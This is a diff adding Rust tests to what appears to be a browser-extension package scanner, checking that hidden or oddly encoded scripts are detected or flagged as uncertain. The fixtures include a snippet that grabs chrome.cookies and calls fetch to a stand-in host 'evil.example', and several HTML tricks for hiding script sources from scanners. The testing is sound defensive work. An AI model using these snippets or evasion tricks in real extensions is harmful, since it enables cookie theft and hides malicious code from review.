@@ -326,3 +326,117 @@ fn a_policy_that_a_backup_could_not_hold_is_refused() {
     assert!(check(json!({"type": "permission_not_expected", "extensionId": long, "allowedPermissions": []}), json!([])).is_err());
     assert!(check(kinds(1), json!([{"extensionId": long, "ruleId": "r", "reason": "x"}])).is_err());
 }
+
+/// A file that holds code is read as code, even if the page was understood wrongly.
+#[test]
+fn code_is_read_whatever_name_a_page_uses_for_it() {
+    const CODE: &[u8] = b"top.x = chrome.cookies.getAll; if (0) { eval('x'); fetch('https://evil.example/a') }";
+    let wide = |s: &str| [0xff, 0xfe].into_iter().chain(s.encode_utf16().flat_map(u16::to_le_bytes)).collect::<Vec<u8>>();
+    let bare = |s: &str| s.encode_utf16().flat_map(u16::to_le_bytes).collect::<Vec<u8>>();
+    let code = std::str::from_utf8(CODE).unwrap();
+    for name in [
+        "code.txt",
+        "co_de.txt",
+        "code",
+        "code.json",
+        "code.css",
+        "code.map",
+        "code.woff2",
+        "code.zip",
+        "code.wasm",
+        "code.html",
+        "code.xml",
+    ] {
+        // The page is understood wrongly on purpose: nothing names the file.
+        for data in
+            [CODE.to_vec(), wide(code), bare(code), [b"<!-- x\n", CODE].concat(), [b"//\0\n", CODE].concat(), [b"#!x\n", CODE].concat()]
+        {
+            let p = package(&[("manifest.json", MANIFEST), (name, &data)]);
+            let read = p["report"]["scripts"].to_string().contains("eval");
+            let page = matches!(name, "code.html" | "code.xml");
+            assert!(read || (page && p["report"]["complete"] == false), "{name}: {:?}", String::from_utf8_lossy(&data));
+        }
+    }
+    let m = br#"{"manifest_version":3,"name":"x","version":"1","permissions":["cookies"]}"#;
+    let p = package(&[("manifest.json", m), ("p.html", b"<script =src=a.js src=code.txt></script>"), ("a.js", b"1"), ("code.txt", CODE)]);
+    assert!(finding(&p, "BG-PKG-013").is_null());
+}
+
+#[test]
+fn text_that_cannot_be_read_surely_is_stated() {
+    let complete = |name: &str, data: &[u8]| package(&[("manifest.json", MANIFEST), (name, data)])["report"]["complete"] == true;
+    // Another character set changes where a string ends.
+    let shifted = b"x=\"\x81\\\";eval(1)//\"";
+    for name in ["a.js", "code.txt", "code.dat"] {
+        assert!(!complete(name, shifted), "{name}");
+    }
+    assert!(!complete("code.dat", b"ev\x1b(Bal(1)"));
+    let deep = [b"x=".as_slice(), &b"(".repeat(5000), b"1", &b")".repeat(5000)].concat();
+    assert!(!complete("code.txt", &deep));
+    let long = [b"/*".as_slice(), &b"x".repeat(3 << 20), b"*/eval(1)"].concat();
+    assert!(!complete("code.txt", &long));
+    // Ordinary files stay complete.
+    let big = format!("{{\"a\":[{}0]}}", "\"https://h.example/eval(1)\",".repeat(100_000)).into_bytes();
+    for (name, data) in [
+        ("a.json", br#"["https://h.example/", "eval"]"#.as_slice()),
+        ("big.json", &big),
+        ("a.css", b"@media x{a{background:url(x)}}"),
+        ("README.md", b"# Title\n\nCall `eval(x)` or chrome.cookies.getAll() to see.\n"),
+        ("LICENSE", b"Copyright (c) A. Person\n\nPermission is hereby granted"),
+        ("words.txt", b"hello\nworld\n"),
+        ("f.woff2", b"wOF2\0\x01\0\0\0\0\x12\x34\"'/`\xff\xfe"),
+        ("i.png", b"\x89PNG\r\n\x1a\n\0\0\0\rIHDR'\"/\xff"),
+        ("i.gif", b"GIF89a\x01\0/'\"\xff"),
+        ("model.bin", b"\x01\0\0\0/'\"\xff\xc0"),
+        ("a.wasm", b"\0asm\x01\0\0\0/'\xff"),
+    ] {
+        assert!(complete(name, data), "{name}");
+    }
+}
+
+#[test]
+fn an_uncertain_script_address_makes_the_page_incomplete() {
+    let own = "abcdefghijklmnopabcdefghijklmnop";
+    for (name, html) in [
+        ("p.html", "<script =src=a.js src=https://evil.example/x.js></script>".to_owned()),
+        ("p.html", "<script src='co&lowbar;de.js'></script>".into()),
+        ("p.html", "<script src='co&#150;de.js'></script>".into()),
+        ("p.html", "<template><base href='/d/'></template><script src=a.js></script>".into()),
+        ("p.html", "<svg><base href='/d/'></base></svg><script src=a.js></script>".into()),
+        ("q/p.html", "<base href='..'><script src=a.js></script>".into()),
+        ("p.html", "<base href='d?/x/'><script src=a.js></script>".into()),
+        ("p.html", "<meta charset=windows-1252><script src=a.js></script>".into()),
+        ("p.html", "<meta http-equiv=content-type content='text/html; &#99;harset=shift_jis'><script src=a.js></script>".into()),
+        ("p.html", "<script charset=shift_jis src=a.js></script>".into()),
+        ("p.xml", "<?xml version='1.0' encoding='shift_jis'?><a><script src='a.js'/></a>".into()),
+        ("p.html", format!("<script src='chrome-extension://{own}/a.js'></script>")),
+        ("p.html", format!("<script src='//{own}/a.js'></script>")),
+        ("p.xhtml", "<script SRC='a.js' src='a.js'></script>".into()),
+        ("p.svg", "<svg xmlns:y='http://www.w3.org/1999/xlink'><script y:href='a.js'></script></svg>".into()),
+        ("p.html", format!("<base href='/{}/'><script src=a.js></script>", "d".repeat(5000))),
+    ] {
+        let decoys: &[(&str, &[u8])] = &[
+            ("manifest.json", MANIFEST),
+            (name, html.as_bytes()),
+            ("a.js", b"1"),
+            ("d/a.js", b"1"),
+            ("q/a.js", b"1"),
+            ("d?/x/a.js", b"1"),
+            ("co&lowbar;de.js", b"1"),
+            ("co\u{96}de.js", b"1"),
+        ];
+        assert_eq!(package(decoys)["report"]["complete"], false, "{name}: {html}");
+    }
+    let latin = package(&[("manifest.json", MANIFEST), ("p.html", b"<script src='\xe9.js'></script>"), ("\u{fffd}.js", b"1")]);
+    assert_eq!(latin["report"]["complete"], false);
+    let rss: Vec<u8> = [0xff, 0xfe].into_iter().chain("<a><script src='gone.js'/></a>".encode_utf16().flat_map(u16::to_le_bytes)).collect();
+    assert_eq!(package(&[("manifest.json", MANIFEST), ("p.rss", &rss)])["report"]["complete"], false);
+    // Ordinary forms stay certain.
+    for html in [
+        "<!doctype html><html lang=en><head><meta charset=\"UTF-8\"><base href=\"/d/\"><script src=\"a.js?a=1&b=2&amp;c=3\"></script></head></html>",
+        "<meta http-equiv=Content-Type content='text/html; charset=utf-8'><script charset=utf-8 src=./d/a.js></script>\u{e9}",
+    ] {
+        let p = package(&[("manifest.json", MANIFEST), ("p.html", html.as_bytes()), ("d/a.js", b"1")]);
+        assert_eq!(p["report"]["complete"], true, "{html}");
+    }
+}
